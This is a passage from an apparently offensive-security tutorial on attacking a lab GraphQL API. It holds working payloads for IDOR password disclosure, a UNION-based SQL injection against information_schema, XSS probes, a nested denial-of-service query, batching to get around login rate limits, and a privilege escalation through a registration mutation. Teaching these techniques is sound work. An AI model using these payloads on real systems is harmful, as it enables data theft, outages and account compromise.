+<p><img class="md-image" src="../../assets/media/93/931ea9073ed8b241.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username &quot;test&quot; for id, username, msg, and role. Response: HTTP 200 OK, returns user data with id, username &quot;test&quot;, msg &quot;Test&quot;, and role &quot;user&quot;." width="1541" height="530" loading="lazy" decoding="async" data-full="../../assets/media/93/931ea9073ed8b241.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username &quot;test&quot; for id, username, msg, and role. Response: HTTP 200 OK, returns user data with id, username &quot;test&quot;, msg &quot;Test&quot;, and role &quot;user&quot;."></p>
+<p>As we can see, we can query the user <code>test</code>'s data without any additional authorization checks. Thus, we successfully confirmed a lack of authorization checks in this GraphQL query.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Exploiting IDOR</h2>
+<p>To demonstrate the impact of this IDOR vulnerability, we need to identify the data that can be accessed without authorization. To do so, we are going to use the following introspection queries to determine all fields of the <code>User</code> type:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  __type<span class="hljs-punctuation">(</span><span class="hljs-symbol">name</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"UserObject"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    name
+    fields <span class="hljs-punctuation">{</span>
+      name
+      <span class="hljs-keyword">type</span> <span class="hljs-punctuation">{</span>
+        name
+        kind
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>As we can see from the result, the <code>User</code> object contains a <code>password</code> field that, presumably, contains the user's password:</p>
+<p><img class="md-image" src="../../assets/media/8f/8f20b0fbd19deec5.webp" alt="GraphQL request and response. Request: POST to /graphql querying type &quot;UserObject&quot; for name and fields with name, type, and kind. Response: Fields include &quot;username&quot; and &quot;password&quot;, both of type &quot;String&quot; and kind &quot;SCALAR&quot;." width="1548" height="439" loading="lazy" decoding="async" data-full="../../assets/media/8f/8f20b0fbd19deec5.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying type &quot;UserObject&quot; for name and fields with name, type, and kind. Response: Fields include &quot;username&quot; and &quot;password&quot;, both of type &quot;String&quot; and kind &quot;SCALAR&quot;."></p>
+<p>Let us adjust the initial GraphQL query to check if we can exploit the IDOR vulnerability to obtain another user's password by adding the <code>password</code> field in the GraphQL query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  user<span class="hljs-punctuation">(</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"test"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    username
+    password
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>From the result, we can see that we have successfully obtained the user's password:</p>
+<p><img class="md-image" src="../../assets/media/85/85d458f859a15841.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username &quot;test&quot; for username and password. Response: HTTP 200 OK, returns username &quot;test&quot; and password as a hashed string." width="1546" height="485" loading="lazy" decoding="async" data-full="../../assets/media/85/85d458f859a15841.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username &quot;test&quot; for username and password. Response: HTTP 200 OK, returns username &quot;test&quot; and password as a hashed string."></p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Injection Attacks<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>One of the most common web vulnerabilities are injection attacks such as <a href="https://academy.hackthebox.com/module/details/33" target="_blank" rel="noopener noreferrer">SQL Injection</a>, <a href="https://academy.hackthebox.com/module/details/103" target="_blank" rel="noopener noreferrer">Cross-Site Scripting (XSS)</a>, and <a href="https://academy.hackthebox.com/module/details/109" target="_blank" rel="noopener noreferrer">Command Injection</a>. Like all web applications, GraphQL implementations can also be vulnerable to these issues.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">SQL Injection</h2>
+<p>Since GraphQL is a query language, the most common use case is fetching data from some kind of storage, typically a database. As SQL databases are one of the most predominant forms of databases, SQL injection vulnerabilities can inherently occur in GraphQL APIs that do not properly sanitize user input from arguments in the SQL queries executed by the backend. Therefore, we should carefully investigate all GraphQL queries, check whether they support arguments, and analyze these arguments for potential SQL injections.</p>
+<p>Using the introspection query discussed earlier and some trial-and-error, we can identify that the backend supports the following queries that require arguments:</p>
+<ul>
+<li><code>post</code></li>
+<li><code>user</code></li>
+<li><code>postByAuthor</code></li>
+</ul>
+<p>To identify if a query requires an argument, we can send the query without any arguments and analyze the response. If the backend expects an argument, the response contains an error that tells us the name of the required argument. For instance, the following error message tells us that the <code>postByAuthor</code> query requires the <code>author</code> argument:</p>
+<p><img class="md-image" src="../../assets/media/57/57de53dc0baa7483.webp" alt="GraphQL request and response. Request: POST to /graphql querying postByAuthor for id and title. Response: HTTP 400 Bad Request, error message states &quot;postByAuthor&quot; argument &quot;author&quot; of type &quot;String&quot; is required but not provided." width="1546" height="634" loading="lazy" decoding="async" data-full="../../assets/media/57/57de53dc0baa7483.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying postByAuthor for id and title. Response: HTTP 400 Bad Request, error message states &quot;postByAuthor&quot; argument &quot;author&quot; of type &quot;String&quot; is required but not provided."></p>
+<p>After supplying the <code>author</code> argument, the query is executed successfully:</p>
+<p><img class="md-image" src="../../assets/media/18/1841a354c96ecf8f.webp" alt="GraphQL request and response. Request: POST to /graphql querying postByAuthor with author &quot;admin&quot; for id and title. Response: HTTP 200 OK, returns posts with ids and titles &quot;Lorem ipsum 1&quot; and &quot;Lorem ipsum 2&quot;." width="1540" height="560" loading="lazy" decoding="async" data-full="../../assets/media/18/1841a354c96ecf8f.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying postByAuthor with author &quot;admin&quot; for id and title. Response: HTTP 200 OK, returns posts with ids and titles &quot;Lorem ipsum 1&quot; and &quot;Lorem ipsum 2&quot;."></p>
+<p>We can now investigate whether the <code>author</code> argument is vulnerable to SQL injection. For instance, if we try a basic SQL injection payload, the query does not return any result:</p>
+<p><img class="md-image" src="../../assets/media/30/3082031ae400c157.webp" alt="GraphQL request and response. Request: POST to /graphql querying postByAuthor with author &quot;admin --&quot; for id and title. Response: HTTP 200 OK, returns postByAuthor as null." width="1549" height="407" loading="lazy" decoding="async" data-full="../../assets/media/30/3082031ae400c157.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying postByAuthor with author &quot;admin --&quot; for id and title. Response: HTTP 200 OK, returns postByAuthor as null."></p>
+<p>Let us move on to the <code>user</code> query. If we try the same payload there, the query still returns the previous result, indicating a SQL injection vulnerability:</p>
+<p><img class="md-image" src="../../assets/media/fe/feaac1c089699367.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt --&quot; for uuid, username, and role. Response: HTTP 200 OK, returns user with uuid &quot;1&quot;, username &quot;htb-stdnt&quot;, and role &quot;user&quot;." width="1546" height="507" loading="lazy" decoding="async" data-full="../../assets/media/fe/feaac1c089699367.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt --&quot; for uuid, username, and role. Response: HTTP 200 OK, returns user with uuid &quot;1&quot;, username &quot;htb-stdnt&quot;, and role &quot;user&quot;."></p>
+<p>If we simply inject a single quote, the response contains a SQL error, confirming the vulnerability:</p>
+<p><img class="md-image" src="../../assets/media/01/011d0249a30c7072.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt&quot; for uuid, username, and role. Response: HTTP 200 OK, error message indicates a SQL syntax error near &quot;htb-stdnt&quot;." width="1541" height="636" loading="lazy" decoding="async" data-full="../../assets/media/01/011d0249a30c7072.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username &quot;htb-stdnt&quot; for uuid, username, and role. Response: HTTP 200 OK, error message indicates a SQL syntax error near &quot;htb-stdnt&quot;."></p>
+<p>Since the SQL query is displayed in the SQL error, we can construct a UNION-based SQL injection query to exfiltrate data from the SQL database. Remember that the database may contain data that cannot be queried through the GraphQL API. As such, we should check for any sensitive data in the database that we can access.</p>
+<p>To construct a UNION-based SQL injection payload, let  us take another look at the results of the introspection query:</p>
+<p><img class="md-image" src="../../assets/media/52/52f75aab18e408c7.webp" alt="GraphQL schema diagram with three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject fields: uuid, id, username, password, role, msg, posts. PostObject fields: uuid, id, title, body, category, authorId, author. Arrows show relationships." width="1521" height="639" loading="lazy" decoding="async" data-full="../../assets/media/52/52f75aab18e408c7.webp" data-caption="GraphQL schema diagram with three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject fields: uuid, id, username, password, role, msg, posts. PostObject fields: uuid, id, title, body, category, authorId, author. Arrows show relationships."></p>
+<p>The vulnerable <code>user</code> query returns a <code>UserObject</code>, so let us focus on that object. As we can see, the object consists of six fields and a link (<code>posts</code>). The fields correspond to columns in the database table. As such, our UNION-based SQL injection payload needs to contain six columns to match the number of columns in the original query. Furthermore, the fields we specify in our GraphQL query correspond to the columns returned in the response. For instance, since the <code>username</code> is a <code>UserObject's</code> third field, querying for the <code>username</code> will result in the third column of our UNION-based payload being reflected in the response.</p>
+<p>As the GraphQL query only returns the first row, we will use the <a href="https://mariadb.com/kb/en/group_concat/" target="_blank" rel="noopener noreferrer">GROUP_CONCAT</a> function to exfiltrate multiple rows at a time. This enables us to exfiltrate all table names in the current database with the following payload:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  user<span class="hljs-punctuation">(</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"x' UNION SELECT 1,2,GROUP_CONCAT(table_name),4,5,6 FROM information_schema.tables WHERE table_schema=database()-- -"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    username
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The response contains all table names concatenated in the <code>username</code> field:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  <span class="hljs-string">"data"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+    <span class="hljs-string">"user"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span>
+      <span class="hljs-string">"username"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"user,secret,post"</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>Since this is a SQL injection vulnerability, similar to any other web application, we can utilize all SQL payloads and attack vectors to enumerate column names and ultimately exfiltrate data. For more details on exploiting SQL injections, check out the <a href="https://academy.hackthebox.com/module/details/33" target="_blank" rel="noopener noreferrer">SQL Injection Fundamentals</a> and <a href="https://academy.hackthebox.com/module/details/188" target="_blank" rel="noopener noreferrer">Advanced SQL Injections</a> modules.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Cross-Site Scripting (XSS)</h2>
+<p>XSS vulnerabilities can occur if GraphQL responses are inserted into the HTML page without proper sanitization. Similar to the above SQL injection vulnerability, we should investigate any GraphQL arguments for potential XSS injection points. However, in this case, neither queries return an XSS payload:</p>
+<p><img class="md-image" src="../../assets/media/7f/7fa77f56eaf5053e.webp" alt="GraphQL request and response. Request: POST to /graphql querying user with username containing a script tag for uuid, username, and role. Response: HTTP 200 OK, returns user as null." width="1548" height="421" loading="lazy" decoding="async" data-full="../../assets/media/7f/7fa77f56eaf5053e.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying user with username containing a script tag for uuid, username, and role. Response: HTTP 200 OK, returns user as null."></p>
+<p>XSS vulnerabilities can also occur if invalid arguments are reflected in error messages. Let us examine the <code>post</code> query, which requires an integer ID as an argument. If we instead submit a string argument containing an XSS payload, we can see that the XSS payload is reflected without proper encoding in the GraphQL error message:</p>
+<p><img class="md-image" src="../../assets/media/dd/ddf7eb49c63f64e7.webp" alt="GraphQL request and response. Request: POST to /graphql querying post with id containing a script tag for id, title, body, category, and author username. Response: HTTP 400 Bad Request, error message indicates invalid id value, expected type &quot;Int&quot;." width="1538" height="632" loading="lazy" decoding="async" data-full="../../assets/media/dd/ddf7eb49c63f64e7.webp" data-caption="GraphQL request and response. Request: POST to /graphql querying post with id containing a script tag for id, title, body, category, and author username. Response: HTTP 400 Bad Request, error message indicates invalid id value, expected type &quot;Int&quot;."></p>
+<p>However, if we attempt to trigger the URL from the corresponding GET parameter by accessing the URL <code>/post?id=&lt;script&gt;alert(1)&lt;/script&gt;</code>, we can observe that the page simply breaks, and the XSS payload is not triggered.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Denial-of-Service (DoS) &amp; Batching Attacks<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Depending on the GraphQL API's configuration, we can create queries that result in exponentially large responses, requiring significant resources to process. Such queries can lead to high hardware utilization on the backend system, potentially leading to a DoS scenario that limits the service's availability to other users.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Denial-of-Service (DoS) Attacks</h2>
+<p>To execute a DoS attack, we must identify a way to construct a query that results in a large response. Let's look at the visualization of the introspection results in <code>GraphQL Voyager</code>. We can identify a loop between the <code>UserObject</code> and <code>PostObject</code> via the <code>author</code> and <code>posts</code> fields:</p>
+<p><img class="md-image" src="../../assets/media/52/52f75aab18e408c7.webp" alt="GraphQL schema diagram with three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject fields: uuid, id, username, password, role, msg, posts. PostObject fields: uuid, id, title, body, category, authorId, author. Arrows show relationships." width="1521" height="639" loading="lazy" decoding="async" data-full="../../assets/media/52/52f75aab18e408c7.webp" data-caption="GraphQL schema diagram with three tables: Query, UserObject, and PostObject. Query includes users, posts, user, postByAuthor, and post. UserObject fields: uuid, id, username, password, role, msg, posts. PostObject fields: uuid, id, title, body, category, authorId, author. Arrows show relationships."></p>
+<p>We can abuse this loop by constructing a query that queries the author of all posts. For each author, we then query the author of all posts again. If we repeat this many times, the result grows exponentially larger, potentially resulting in a DoS scenario.</p>
+<p>Since the <code>posts</code> object is a <code>connection</code>, we need to specify the <code>edges</code> and <code>node</code> fields to obtain a reference to the corresponding <code>Post</code> object. As an example, let us query the author of all posts. From there, we will query all posts by each author and then the author's username for each of these posts:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  posts <span class="hljs-punctuation">{</span>
+    author <span class="hljs-punctuation">{</span>
+      posts <span class="hljs-punctuation">{</span>
+        edges <span class="hljs-punctuation">{</span>
+          node <span class="hljs-punctuation">{</span>
+            author <span class="hljs-punctuation">{</span>
+              username
+            <span class="hljs-punctuation">}</span>
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>This is an infinite loop we can repeat as many times as we want. If we take a look at the result of this query, it is already quite large because the response grows exponentially larger with each iteration of the loop we query:</p>
+<p><img class="md-image" src="../../assets/media/07/07f9cdd72df8eed2.webp" alt="GraphiQL interface showing a query and response. Query: retrieves posts with author and username. Response: data includes posts with author username &quot;admin&quot;." width="1134" height="445" loading="lazy" decoding="async" data-full="../../assets/media/07/07f9cdd72df8eed2.webp" data-caption="GraphiQL interface showing a query and response. Query: retrieves posts with author and username. Response: data includes posts with author username &quot;admin&quot;."></p>
+<p>Making our initial query large will significantly slow down the server, potentially causing availability issues for other users. For instance, the following query crashes the <code>GraphiQL</code> instance:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>
+  posts <span class="hljs-punctuation">{</span>
+    author <span class="hljs-punctuation">{</span>
+      posts <span class="hljs-punctuation">{</span>
+        edges <span class="hljs-punctuation">{</span>
+          node <span class="hljs-punctuation">{</span>
+            author <span class="hljs-punctuation">{</span>
+              posts <span class="hljs-punctuation">{</span>
+                edges <span class="hljs-punctuation">{</span>
+                  node <span class="hljs-punctuation">{</span>
+                    author <span class="hljs-punctuation">{</span>
+                      posts <span class="hljs-punctuation">{</span>
+                        edges <span class="hljs-punctuation">{</span>
+                          node <span class="hljs-punctuation">{</span>
+                            author <span class="hljs-punctuation">{</span>
+                              posts <span class="hljs-punctuation">{</span>
+                                edges <span class="hljs-punctuation">{</span>
+                                  node <span class="hljs-punctuation">{</span>
+                                    author <span class="hljs-punctuation">{</span>
+                                      posts <span class="hljs-punctuation">{</span>
+                                        edges <span class="hljs-punctuation">{</span>
+                                          node <span class="hljs-punctuation">{</span>
+                                            author <span class="hljs-punctuation">{</span>
+                                              posts <span class="hljs-punctuation">{</span>
+                                                edges <span class="hljs-punctuation">{</span>
+                                                  node <span class="hljs-punctuation">{</span>
+                                                    author <span class="hljs-punctuation">{</span>
+                                                      posts <span class="hljs-punctuation">{</span>
+                                                        edges <span class="hljs-punctuation">{</span>
+                                                          node <span class="hljs-punctuation">{</span>
+                                                            author <span class="hljs-punctuation">{</span>
+                                                              posts <span class="hljs-punctuation">{</span>
+                                                                edges <span class="hljs-punctuation">{</span>
+                                                                  node <span class="hljs-punctuation">{</span>
+                                                                    author <span class="hljs-punctuation">{</span>
+                                                                      username
+                                                                    <span class="hljs-punctuation">}</span>
+                                                                  <span class="hljs-punctuation">}</span>
+                                                                <span class="hljs-punctuation">}</span>
+                                                              <span class="hljs-punctuation">}</span>
+                                                            <span class="hljs-punctuation">}</span>
+                                                          <span class="hljs-punctuation">}</span>
+                                                        <span class="hljs-punctuation">}</span>
+                                                      <span class="hljs-punctuation">}</span>
+                                                    <span class="hljs-punctuation">}</span>
+                                                  <span class="hljs-punctuation">}</span>
+                                                <span class="hljs-punctuation">}</span>
+                                              <span class="hljs-punctuation">}</span>
+                                            <span class="hljs-punctuation">}</span>
+                                          <span class="hljs-punctuation">}</span>
+                                        <span class="hljs-punctuation">}</span>
+                                      <span class="hljs-punctuation">}</span>
+                                    <span class="hljs-punctuation">}</span>
+                                  <span class="hljs-punctuation">}</span>
+                                <span class="hljs-punctuation">}</span>
+                              <span class="hljs-punctuation">}</span>
+                            <span class="hljs-punctuation">}</span>
+                          <span class="hljs-punctuation">}</span>
+                        <span class="hljs-punctuation">}</span>
+                      <span class="hljs-punctuation">}</span>
+                    <span class="hljs-punctuation">}</span>
+                  <span class="hljs-punctuation">}</span>
+                <span class="hljs-punctuation">}</span>
+              <span class="hljs-punctuation">}</span>
+            <span class="hljs-punctuation">}</span>
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+
+</code></pre></div><p><img class="md-image" src="../../assets/media/f9/f936b7f383171fee.webp" alt="Error page with message &quot;Aw, Snap! Something went wrong while displaying this webpage.&quot; Error code: 4. Options to learn more or reload." width="1137" height="440" loading="lazy" decoding="async" data-full="../../assets/media/f9/f936b7f383171fee.webp" data-caption="Error page with message &quot;Aw, Snap! Something went wrong while displaying this webpage.&quot; Error code: 4. Options to learn more or reload."></p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Batching Attacks</h2>
+<p>Batching in GraphQL refers to executing multiple queries with a single request. We can do so by directly supplying multiple queries in a JSON list in the HTTP request. For instance, we can query the ID of the user <code>admin</code> and the title of the first post in a single request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/graphql</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>172.17.0.2
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>86
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json
+
+<span class="language-dns">[
+	{
+		<span class="hljs-string">"query"</span>:<span class="hljs-string">"{user(username: <span class="hljs-char escape_">\"</span>admin<span class="hljs-char escape_">\"</span>) {uuid}}"</span>
+	},
+	{
+		<span class="hljs-string">"query"</span>:<span class="hljs-string">"{post(id: 1) {title}}"</span>
+	}
+]
+</span></code></pre></div><p>The response contains the requested information in the same structure we provided the query in:</p>
+<p><img class="md-image" src="../../assets/media/26/261aef416429b641.webp" alt="GraphQL request and response. Request: two queries, one for user with username &quot;admin&quot; to get uuid, another for post with id 1 to get title. Response: user uuid &quot;3&quot;, post title &quot;Lorem ipsum 1&quot;." width="1551" height="637" loading="lazy" decoding="async" data-full="../../assets/media/26/261aef416429b641.webp" data-caption="GraphQL request and response. Request: two queries, one for user with username &quot;admin&quot; to get uuid, another for post with id 1 to get title. Response: user uuid &quot;3&quot;, post title &quot;Lorem ipsum 1&quot;."></p>
+<p>Batching is not a security vulnerability but an intended feature that can be enabled or disabled. However, batching can lead to security issues if GraphQL queries are used for sensitive processes such as user login. Since batching enables an attacker to provide multiple GraphQL queries in a single request, it can potentially be used to conduct brute-force attacks with significantly fewer HTTP requests. This could lead to bypasses of security measures in place to prevent brute-force attacks, such as rate limits.</p>
+<p>For instance, assume a web application uses GraphQL queries for user login. The GraphQL endpoint is protected by a rate limit, allowing only five requests per second. An attacker can brute-force user accounts at a rate of only five passwords per second. However, using GraphQL batching, an attacker can put multiple login queries into a single HTTP request. Assuming the attacker constructs an HTTP request containing 1000 different GraphQL login queries, the attacker can now brute-force user accounts with up to 5000 passwords per second, rendering the rate limit ineffective. Thus, GraphQL batching can enable powerful brute-force attacks.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Mutations<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In the <code>Introduction to GraphQL</code> section, we discussed various basic elements of GraphQL queries. However, you might have noticed that we only discussed ways to read data. Just like REST APIs, GraphQL also provides a way to modify data: <code>mutations</code>.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">What are mutations?</h2>
+<p>Mutations are GraphQL queries that modify server data. They can be used to create new objects, update existing objects, or delete existing objects.</p>
+<p>Let us start by identifying all mutations supported by the backend and their arguments. We will use the following introspection query:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-keyword">query</span> <span class="hljs-punctuation">{</span>
+  __schema <span class="hljs-punctuation">{</span>
+    mutationType <span class="hljs-punctuation">{</span>
+      name
+      fields <span class="hljs-punctuation">{</span>
+        name
+        args <span class="hljs-punctuation">{</span>
+          name
+          defaultValue
+          <span class="hljs-keyword">type</span> <span class="hljs-punctuation">{</span>
+            <span class="hljs-punctuation">...</span>TypeRef
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+
+<span class="hljs-keyword">fragment</span> TypeRef <span class="hljs-keyword">on</span> __Type <span class="hljs-punctuation">{</span>
+  kind
+  name
+  ofType <span class="hljs-punctuation">{</span>
+    kind
+    name
+    ofType <span class="hljs-punctuation">{</span>
+      kind
+      name
+      ofType <span class="hljs-punctuation">{</span>
+        kind
+        name
+        ofType <span class="hljs-punctuation">{</span>
+          kind
+          name
+          ofType <span class="hljs-punctuation">{</span>
+            kind
+            name
+            ofType <span class="hljs-punctuation">{</span>
+              kind
+              name
+              ofType <span class="hljs-punctuation">{</span>
+                kind
+                name
+              <span class="hljs-punctuation">}</span>
+            <span class="hljs-punctuation">}</span>
+          <span class="hljs-punctuation">}</span>
+        <span class="hljs-punctuation">}</span>
+      <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>From the result, we can identify a mutation <code>registerUser</code>, presumably allowing us to create new users. The mutation requires a <code>RegisterUserInput</code> object as an input:</p>
+<p><img class="md-image" src="../../assets/media/94/9405992d4cf69b81.webp" alt="GraphiQL interface showing a query and response. Query: retrieves schema mutation type fields and arguments. Response: mutation type &quot;Mutation&quot; with field &quot;registerUser&quot;, argument &quot;input&quot; of type &quot;RegisterUserInput&quot;." width="1127" height="588" loading="lazy" decoding="async" data-full="../../assets/media/94/9405992d4cf69b81.webp" data-caption="GraphiQL interface showing a query and response. Query: retrieves schema mutation type fields and arguments. Response: mutation type &quot;Mutation&quot; with field &quot;registerUser&quot;, argument &quot;input&quot; of type &quot;RegisterUserInput&quot;."></p>
+<p>We can now query all fields of the  <code>RegisterUserInput</code> object with the following introspection query to obtain all fields that we can use in the mutation:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-punctuation">{</span>   
+  __type<span class="hljs-punctuation">(</span><span class="hljs-symbol">name</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"RegisterUserInput"</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    name
+    inputFields <span class="hljs-punctuation">{</span>
+      name
+      description
+      defaultValue
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>From the result, we can identify that we can provide the new user's <code>username</code>, <code>password</code>, <code>role</code>, and <code>msg</code>:</p>
+<p><img class="md-image" src="../../assets/media/95/95432c442e471900.webp" alt="GraphiQL interface showing a query and response. Query: retrieves type &quot;RegisterUserInput&quot; with input fields. Response: fields include &quot;username&quot;, &quot;password&quot;, &quot;role&quot;, and &quot;msg&quot;, all with null descriptions and default values." width="1121" height="592" loading="lazy" decoding="async" data-full="../../assets/media/95/95432c442e471900.webp" data-caption="GraphiQL interface showing a query and response. Query: retrieves type &quot;RegisterUserInput&quot; with input fields. Response: fields include &quot;username&quot;, &quot;password&quot;, &quot;role&quot;, and &quot;msg&quot;, all with null descriptions and default values."></p>
+<p>As we identified earlier, we need to provide the password as an MD5 hash. To hash our password, we can use the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n 'password' | md5sum
+
+5f4dcc3b5aa765d61d8327deb882cf99  -
+</code></pre></div><p>With the hashed password, we can now finally register a new user by running the mutation:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-keyword">mutation</span> <span class="hljs-punctuation">{</span>
+  registerUser<span class="hljs-punctuation">(</span><span class="hljs-symbol">input</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"vautia"</span>, <span class="hljs-symbol">password</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"5f4dcc3b5aa765d61d8327deb882cf99"</span>, <span class="hljs-symbol">role</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"user"</span>, <span class="hljs-symbol">msg</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"newUser"</span><span class="hljs-punctuation">}</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    user <span class="hljs-punctuation">{</span>
+      username
+      password
+      msg
+      role
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The result contains the fields we queried in the mutation's body so that we can check for errors:</p>
+<p><img class="md-image" src="../../assets/media/a3/a34995a0871d677d.webp" alt="GraphiQL interface showing a mutation and response. Mutation: registerUser with input username &quot;vautia&quot; and password. Response: user data includes username &quot;vautia&quot;, password, message &quot;newUser&quot;, and role &quot;user&quot;." width="1114" height="292" loading="lazy" decoding="async" data-full="../../assets/media/a3/a34995a0871d677d.webp" data-caption="GraphiQL interface showing a mutation and response. Mutation: registerUser with input username &quot;vautia&quot; and password. Response: user data includes username &quot;vautia&quot;, password, message &quot;newUser&quot;, and role &quot;user&quot;."></p>
+<p>We can now successfully log in to the application with our newly registered user.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Exploitation with Mutations</h2>
+<p>To identify potential attack vectors through mutations, we must thoroughly examine all supported mutations and their corresponding inputs. In this case, we can provide the <code>role</code> argument for newly registered users, which might enable us to create users with a different role than the default role, potentially allowing us to escalate privileges.</p>
